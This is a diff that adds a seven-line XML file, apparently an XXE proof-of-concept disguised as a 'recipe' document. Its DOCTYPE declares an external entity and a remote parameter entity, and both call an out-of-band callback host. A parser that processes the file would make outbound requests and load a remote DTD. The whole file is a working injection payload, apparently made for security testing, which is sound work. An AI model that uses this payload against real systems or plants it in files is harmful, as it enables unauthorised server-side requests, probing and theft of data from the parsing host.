@@ -1,0 +1,7 @@
+<?xml version="1.0"?>
+<!DOCTYPE recipe [
+  <!ENTITY xxe SYSTEM "http://iqup8uk43l7j945xkq855tac9ibwy9ufn.oob.whatisthisington.com/xxe-xml-system">
+  <!ENTITY % remote SYSTEM "http://iqup8uk43l7j945xkq855tac9ibwy9ufn.oob.whatisthisington.com/xxe-xml-param">
+  %remote;
+]>
+<recipe><name>mugalatoogin PoC &xxe;</name></recipe>
